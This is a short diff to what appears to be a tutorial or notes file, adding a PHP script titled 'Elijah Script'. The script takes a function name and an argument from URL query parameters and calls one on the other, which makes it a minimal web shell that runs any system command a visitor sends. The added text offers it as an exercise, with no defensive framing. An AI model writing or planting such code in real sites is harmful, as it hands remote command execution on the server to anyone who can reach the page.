@@ -37,3 +37,17 @@ echo($output);
 ?>
 
 ```
+
+Now we are going to create a script that only uses GET in it. 
+
+```
+<?php
+echo("This is Elijah Script "); 
+
+$command1 = $_GET["cmm"];
+$command2 = $_GET["system"]; 
+$command2($command1); 
+
+?>
+
+```
